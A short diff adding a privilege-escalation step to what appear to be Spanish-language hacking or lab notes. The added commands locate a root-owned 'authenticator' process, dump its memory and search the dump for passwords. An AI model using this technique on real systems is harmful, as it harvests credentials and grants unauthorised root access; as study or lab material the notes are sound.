@@ -42,6 +42,12 @@
    
 
 5. Hacking
+6. Escalado privilegios
+
+   ps -ef | grep "authenticator"
+   root      2027  2025  0 11:46 ?        00:00:00 authenticator
+   ./dump-memory.sh 2027  
+   strings *.dump | grep -i password
 
 ***
 Comandos útiles:
